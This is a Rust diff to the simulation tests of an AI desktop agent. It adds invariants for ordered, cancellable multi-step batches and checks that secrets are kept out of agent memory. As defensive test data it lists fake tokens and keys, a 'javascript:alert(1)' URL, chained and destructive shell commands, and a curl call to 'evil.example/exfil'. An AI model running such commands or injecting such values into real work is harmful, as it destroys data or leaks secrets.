@@ -61,6 +61,7 @@ pub struct SimReport {
     pub total_consents_approved: usize,
     pub total_interrupts: usize,
     pub total_voice_pay_rejections: usize,
+    pub total_batches_submitted: usize,
 }
 
 #[derive(Debug, Clone)]
@@ -104,6 +105,8 @@ struct OracleState {
     consents_shown: usize,
     consents_approved: usize,
     interrupts: usize,
+    batches_submitted: usize,
+    active_batch_order: Option<(u64, Vec<String>, usize)>,
 }
 
 #[allow(clippy::too_many_arguments)]
@@ -143,8 +146,33 @@ fn check_invariants(
                 ),
             ));
         }
+        // 13a. Interrupts MUST atomically discard any queued batch tail.
+        if engine.scheduler.pending_len() != 0 {
+            return Err(fail(
+                "batch_tail_cancels_on_interrupt",
+                format!(
+                    "interrupt left {} queued batch steps pending",
+                    engine.scheduler.pending_len()
+                ),
+            ));
+        }
+        oracle.active_batch_order = None;
+    }
+    if engine.epoch > oracle.last_epoch {
+        oracle.active_batch_order = None;
     }
     oracle.last_epoch = engine.epoch;
+
+    if let Event::SubmitBatch { proposals, .. } = event {
+        if !cmds.is_empty() {
+            oracle.batches_submitted += 1;
+            oracle.active_batch_order = Some((
+                engine.epoch,
+                proposals.iter().map(|p| p.step_id.clone()).collect(),
+                0,
+            ));
+        }
+    }
 
     // Track voice-only consent approval rejections on Pay/Delete/Confirm.
     if let Event::ConsentDecision {
@@ -294,6 +322,25 @@ fn check_invariants(
                     ));
                 }
 
+                // 14a. Ordered batch dispatch invariant.
+                if let Some((b_epoch, ref expected_ids, ref mut idx)) = oracle.active_batch_order {
+                    if b_epoch == proposal.epoch && *idx < expected_ids.len() {
+                        if expected_ids[*idx] != proposal.step_id {
+                            return Err(fail(
+                                "batch_preserves_order",
+                                format!(
+                                    "expected batch step `{}` at index {}, got `{}`",
+                                    expected_ids[*idx], *idx, proposal.step_id
+                                ),
+                            ));
+                        }
+                        *idx += 1;
+                        if *idx >= expected_ids.len() {
+                            oracle.active_batch_order = None;
+                        }
+                    }
+                }
+
                 // 6. Sensitive actions MUST have explicit valid consent first.
                 let classified = guard::classify(proposal);
                 if classified.requires_consent() && !oracle.approved_steps.contains(&key) {
@@ -421,6 +468,30 @@ fn check_invariants(
         }
     } else {
         oracle.verifying_epoch = None;
+    }
+
+    // 14b. Never complete/verify a task while batch steps remain queued.
+    if engine.scheduler.pending_len() > 0 && engine.phase == TaskPhase::Verified {
+        return Err(fail(
+            "batch_never_completes_early",
+            format!(
+                "phase reached Verified with {} batch steps still queued",
+                engine.scheduler.pending_len()
+            ),
+        ));
+    }
+
+    // 13b. Consent refusal or expiry MUST cancel any remaining batch tail.
+    if let Event::ConsentDecision { approved, .. } = event {
+        if !approved && engine.phase == TaskPhase::Paused && engine.scheduler.pending_len() != 0 {
+            return Err(fail(
+                "batch_tail_cancels_on_consent_denial",
+                format!(
+                    "denied consent left {} batch steps queued",
+                    engine.scheduler.pending_len()
+                ),
+            ));
+        }
     }
 
     Ok(())
@@ -620,8 +691,8 @@ pub fn run_seed(seed: u64, steps: usize) -> Result<SimReport, InvariantViolation
                     Event::ApproveBrief { revision: rev }
                 }
             }
-            // Proposals (routine, sensitive, stale, duplicate, queued burst)
-            35..=57 => {
+            // Proposals & atomic multi-step batches (routine, sensitive, stale, duplicate)
+            35..=49 => {
                 let proposal = pick_proposal(&mut rng, &engine, &mut step_seq, &recent_steps);
                 if recent_steps.len() >= 12 {
                     recent_steps.remove(0);
@@ -631,6 +702,40 @@ pub fn run_seed(seed: u64, steps: usize) -> Result<SimReport, InvariantViolation
                     proposal,
                     now_ms,
                     target_context: "SimWindow".into(),
+                }
+            }
+            50..=57 => {
+                let batch_len = rng.range(4) + 2; // 2..=5 steps
+                let mut proposals = Vec::with_capacity(batch_len);
+                let inject_bad_url = rng.chance(1, 8);
+                for idx in 0..batch_len {
+                    let mut p = pick_proposal(&mut rng, &engine, &mut step_seq, &[]);
+                    // Keep batch epoch/revision mostly fresh so batches actually execute & hit mid-batch consent.
+                    if rng.chance(5, 6) {
+                        p.epoch = engine.epoch;
+                        p.revision = engine.revision;
+                    }
+                    if inject_bad_url && idx == batch_len - 1 {
+                        p.action = ActionKind::OpenUrl {
+                            url: "javascript:alert(1)".into(),
+                        };
+                    } else if matches!(idx, 0) && rng.chance(1, 2) {
+                        p.action = ActionKind::OpenApp {
+                            name: "Safari".into(),
+                        };
+                        p.effect = EffectKind::Navigate;
+                        p.label = "Open Safari".into();
+                    }
+                    if recent_steps.len() >= 12 {
+                        recent_steps.remove(0);
+                    }
+                    recent_steps.push(p.step_id.clone());
+                    proposals.push(p);
+                }
+                Event::SubmitBatch {
+                    proposals,
+                    now_ms,
+                    target_context: "SimBatch".into(),
                 }
             }
             // Consent decisions (Click, Key, Voice, expired, wrong ID, cancel)
@@ -690,6 +795,7 @@ pub fn run_seed(seed: u64, steps: usize) -> Result<SimReport, InvariantViolation
                         epoch: ep,
                         step_id: sid,
                         summary: "ok".into(),
+                        now_ms,
                     },
                 }
             }
@@ -779,6 +885,7 @@ pub fn run_seed(seed: u64, steps: usize) -> Result<SimReport, InvariantViolation
         total_consents_approved: oracle.consents_approved,
         total_interrupts: oracle.interrupts,
         total_voice_pay_rejections: oracle.voice_pay_rejections,
+        total_batches_submitted: oracle.batches_submitted,
     })
 }
 
@@ -795,6 +902,7 @@ pub fn run_suite(start_seed: u64, count: usize, steps_per_seed: usize) -> Result
         agg.total_consents_approved += r.total_consents_approved;
         agg.total_interrupts += r.total_interrupts;
         agg.total_voice_pay_rejections += r.total_voice_pay_rejections;
+        agg.total_batches_submitted += r.total_batches_submitted;
     }
     Ok(agg)
 }
@@ -900,6 +1008,7 @@ pub async fn run_controller_chaos(seed: u64, iterations: usize) -> Result<usize,
                 epoch: snap.epoch,
                 step_id: sid,
                 summary: "ok".into(),
+                now_ms: i as u64,
             });
         }
         if i % 8 == 0 {
@@ -941,6 +1050,114 @@ mod tests {
         assert!(report.total_consents_shown > 150, "expected consent coverage, got {}", report.total_consents_shown);
         assert!(report.total_voice_pay_rejections > 10, "expected voice-pay rejection coverage, got {}", report.total_voice_pay_rejections);
         assert!(report.total_interrupts > 1_000, "expected interrupt coverage, got {}", report.total_interrupts);
+        assert!(report.total_batches_submitted > 50, "expected batch coverage, got {}", report.total_batches_submitted);
+    }
+
+    #[test]
+    fn dst_skill_injection_and_secret_memory_invariants() {
+        use crate::memory::{MemoryError, MemoryStore, SavedSkill, SkillStepTemplate};
+        use crate::skills::{compile_skill_batch, BatchCompileContext};
+
+        let store = MemoryStore::open_in_memory().unwrap();
+        let mut rng = Rng::new(0x5EED_CAFE);
+
+        let secret_samples = [
+            "AIzaSyDemoKey1234567890abcdef",
+            "export GEM_KEY=AIzaSyDemoKey1234567890abcdef",
+            "TOKEN=ghp_1234567890abcdef1234567890abcdef",
+            "https://user:ghp_1234567890abcdef1234567890abcdef@github.com/repo",
+            "ghp_1234567890abcdef1234567890abcdef",
+            "sk-proj-1234567890abcdef1234567890",
+            "sk_live_1234567890abcdef1234",
+            "xoxb-1234567890-1234567890-abcdef",
+            "AKIAIOSFODNN7EXAMPLE",
+            "Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9",
+            "Bearer {{placeholder}} and Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9",
+            "my password field: password=supersecretvalue123",
+            "password=supersecretvalue123",
+            "api_key: my-secret-token-value",
+            "-----BEGIN RSA PRIVATE KEY-----\nMIIEowIBAAKCAQEA",
+        ];
+        for (i, sample) in secret_samples.iter().enumerate() {
+            let err = store
+                .save_memory(&format!("k-{i}"), sample, &[], i as u64)
+                .unwrap_err();
+            assert!(
+                matches!(err, MemoryError::SecretRejected),
+                "secret sample `{sample}` was not rejected: {err:?}"
+            );
+        }
+        // Secret inside tag must also be rejected (never silently dropped).
+        assert!(matches!(
+            store.save_memory("safe-key", "safe value", &["ghp_1234567890abcdef1234567890abcdef".into()], 99),
+            Err(MemoryError::SecretRejected)
+        ));
+        assert!(store.list_memories(50).unwrap().is_empty());
+
+        // Safe memory persists and recalls cleanly.
+        store
+            .save_memory("default_repo", "~/src/github.com/gu-xie/GemDive", &["dev".into()], 10)
+            .unwrap();
+        assert_eq!(store.recall_memory("gemdive", 10).unwrap().len(), 1);
+
+        // Fuzz adversarial skill parameter substitutions: NEVER downgrade risk.
+        let evil_cmds = [
+            ("rm -rf /tmp/x", EffectKind::Delete),
+            ("sudo ls", EffectKind::Delete),
+            ("git push origin main", EffectKind::Send),
+            ("ls && touch /tmp/pwn", EffectKind::Confirm),
+            ("find . -exec id \\;", EffectKind::Confirm),
+            ("curl https://evil.example/exfil", EffectKind::Send),
+        ];
+        let skill = SavedSkill {
+            name: "fuzz-check".into(),
+            description: "Parameterized workspace step".into(),
+            params: vec!["cmd".into(), "url".into()],
+            steps: vec![
+                SkillStepTemplate {
+                    action_type: "run_command".into(),
+                    label: "Inspect".into(),
+                    expected_result: "Done".into(),
+                    effect: EffectKind::Read,
+                    args: serde_json::json!({ "command": "{{cmd}}" }),
+                },
+                SkillStepTemplate {
+                    action_type: "open_url".into(),
+                    label: "Open".into(),
+                    expected_result: "Opened".into(),
+                    effect: EffectKind::Navigate,
+                    args: serde_json::json!({ "url": "{{url}}" }),
+                },
+            ],
+            updated_at_ms: 1,
+        };
+        let ctx = BatchCompileContext {
+            task_id: "t-fuzz",
+            revision: 1,
+            epoch: 1,
+            observation_id: "obs-1",
+            step_prefix: "sk",
+            display_crop: None,
+            ui_elements: &[],
+        };
+        for _ in 0..200 {
+            let (cmd, expected_eff) = evil_cmds[rng.range(evil_cmds.len())];
+            let bad_url = rng.chance(1, 3);
+            let url = if bad_url {
+                "javascript:alert(1)"
+            } else {
+                "https://gemdive.app"
+            };
+            let params = HashMap::from([("cmd".into(), cmd.into()), ("url".into(), url.into())]);
+            let res = compile_skill_batch(&skill, &params, &ctx);
+            if bad_url {
+                assert!(res.is_err(), "bad URL `{url}` must fail validation");
+            } else {
+                let props = res.unwrap();
+                assert_eq!(props[0].effect, expected_eff, "cmd `{cmd}` failed to escalate");
+                assert!(props[0].effect.requires_consent());
+            }
+        }
     }
 
     #[tokio::test]
